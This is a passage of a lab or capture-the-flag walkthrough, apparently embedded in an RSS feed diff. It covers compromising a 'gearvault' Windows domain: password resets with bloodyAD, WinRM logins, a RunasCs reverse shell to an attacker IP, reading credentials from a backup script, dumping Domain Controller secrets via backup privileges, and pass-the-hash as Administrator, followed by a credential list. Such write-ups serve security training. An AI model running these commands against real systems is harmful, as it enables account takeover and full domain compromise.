+</span></span></span><span style="display:flex;"><span>  set password <span style="color:#e6db74">&#39;m.kelly&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Reset m.kelly password" loading="lazy" src="/images/hsm/gearvault/34.png"></p>
+<p>Then I connected over WinRM:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.gearvault.local -u m.kelly -p <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as m.kelly" loading="lazy" src="/images/hsm/gearvault/35.png"></p>
+<p><img alt="m.kelly shell" loading="lazy" src="/images/hsm/gearvault/36.png"></p>
+<hr>
+<h3 id="mkelly--csanches">m.kelly → c.sanches</h3>
+<p>I knew administrators logged directly into the Domain Controller and kept tools, scripts, and scheduled maintenance jobs in <code>C:\IT</code>, but <code>m.kelly</code> had no read access to that directory.</p>
+<p><img alt="C:\\IT access denied" loading="lazy" src="/images/hsm/gearvault/37.png"></p>
+<p>BloodHound showed that <code>c.sanches</code> was a member of the IT admins group, making that account the next target.</p>
+<p><img alt="c.sanches in IT admins" loading="lazy" src="/images/hsm/gearvault/38.png"></p>
+<p><code>c.sanches</code> was not a member of Remote Management Users, so WinRM would not work. I reset the password and used RunasCs to run commands in that user&rsquo;s context instead.</p>
+<p><img alt="RunasCs note" loading="lazy" src="/images/hsm/gearvault/39.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host DC01.gearvault.local -d gearvault.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -u <span style="color:#e6db74">&#39;b.brown&#39;</span> -p <span style="color:#e6db74">&#39;BrowN!!!2026&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  set password <span style="color:#e6db74">&#39;c.sanches&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Reset c.sanches password" loading="lazy" src="/images/hsm/gearvault/40.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>./RunasCs.exe c.sanches Password123! cmd.exe -r <span style="color:#ae81ff">192.168</span>.211.<span style="color:#ae81ff">2</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">2491</span> -l <span style="color:#ae81ff">2</span>
+</span></span></code></pre></div><p><img alt="RunasCs" loading="lazy" src="/images/hsm/gearvault/41.png"></p>
+<p><img alt="Shell as c.sanches" loading="lazy" src="/images/hsm/gearvault/42.png"></p>
+<hr>
+<h3 id="cit-recruitment">C:\IT Recruitment</h3>
+<p>Inside <code>C:\IT</code> I found three directories:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Logs
+</span></span><span style="display:flex;"><span>Scripts
+</span></span><span style="display:flex;"><span>Tools
+</span></span></code></pre></div><p><img alt="C:\\IT directories" loading="lazy" src="/images/hsm/gearvault/43.png"></p>
+<p>Recursively listing them showed a backup script:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>Get-ChildItem -Recurse
+</span></span></code></pre></div><p><img alt="C:\\IT recursive listing" loading="lazy" src="/images/hsm/gearvault/44.png"></p>
+<p><code>Backup-SystemSTate.ps1</code> contained credentials for <code>svc-backup</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Backup#Svc2026
+</span></span></code></pre></div><p><img alt="Backup script credentials" loading="lazy" src="/images/hsm/gearvault/45.png"></p>
+<p>The account was disabled:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u svc-backup -p <span style="color:#e6db74">&#39;Backup#Svc2026&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="svc-backup disabled" loading="lazy" src="/images/hsm/gearvault/46.png"></p>
+<p>BloodHound confirmed the same.</p>
+<p><img alt="BloodHound disabled account" loading="lazy" src="/images/hsm/gearvault/47.png"></p>
+<p>In <code>C:\IT\Tools</code> there was a helper named <code>Unlock-Account.exe</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>PS C:\IT&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\IT
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode          LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----          -------------         ------ ----
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">18</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">9</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">02</span> AM                Logs
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">22</span> PM                Scripts
+</span></span><span style="display:flex;"><span>d-----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">17</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">20</span> PM                Tools
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PS C:\IT&gt; cd Tools
+</span></span><span style="display:flex;"><span>PS C:\IT\Tools&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\IT\Tools
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode          LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----          -------------         ------ ----
+</span></span><span style="display:flex;"><span>-a----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">7</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">7</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">02</span> PM          <span style="color:#ae81ff">32256</span> ntrights.exe
+</span></span><span style="display:flex;"><span>-a----  <span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">17</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">20</span> PM           <span style="color:#ae81ff">5120</span> Unlock-Account.exe
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PS C:\IT\Tools&gt; ./Unlock-Account.exe svc-backup
+</span></span><span style="display:flex;"><span>enabled + unlocked<span style="color:#960050;background-color:#1e0010">:</span> svc-backup
+</span></span></code></pre></div><p><img alt="Unlock account" loading="lazy" src="/images/hsm/gearvault/48.png"></p>
+<p>NetExec now authenticated successfully.</p>
+<p><img alt="svc-backup works" loading="lazy" src="/images/hsm/gearvault/49.png"></p>
+<hr>
+<h3 id="domain-controller-administrator-access">Domain Controller Administrator Access</h3>
+<p>The <code>svc-backup</code> account had backup privileges, so I used the NetExec <code>backup_operator</code> module to dump the Domain Controller secrets:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.gearvault.local -u <span style="color:#e6db74">&#39;svc-backup&#39;</span> -p <span style="color:#e6db74">&#39;Backup#Svc2026&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --smb-timeout <span style="color:#ae81ff">30</span> -M backup_operator
+</span></span></code></pre></div><p><img alt="backup_operator module" loading="lazy" src="/images/hsm/gearvault/50.png"></p>
+<p>This returned the Administrator hash:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>dd8b98b5c8b8465dcee4360c9581aca9
+</span></span></code></pre></div><p>I authenticated with the hash using evil-winrm-py:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.gearvault.local -u Administrator -H <span style="color:#e6db74">&#39;dd8b98b5c8b8465dcee4360c9581aca9&#39;</span>
+</span></span></code></pre></div><p><img alt="Administrator shell" loading="lazy" src="/images/hsm/gearvault/51.png"></p>
+<p><img alt="Privileges" loading="lazy" src="/images/hsm/gearvault/53.png"></p>
+<p><img alt="Final shell" loading="lazy" src="/images/hsm/gearvault/54.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>shop_svc:sysadmin via db_owner escalation
+</span></span><span style="display:flex;"><span>b.brown:BrowN!!!2026
+</span></span><span style="display:flex;"><span>m.kelly:Password123!
+</span></span><span style="display:flex;"><span>c.sanches:Password123!
+</span></span><span style="display:flex;"><span>svc-backup:Backup#Svc2026
+</span></span><span style="display:flex;"><span>Administrator:dd8b98b5c8b8465dcee4360c9581aca9
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:FLAG[sqli_t0_rce_0n_web01]
+</span></span><span style="display:flex;"><span>root:FLAG[SeBackupPrivilege_ftw]
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
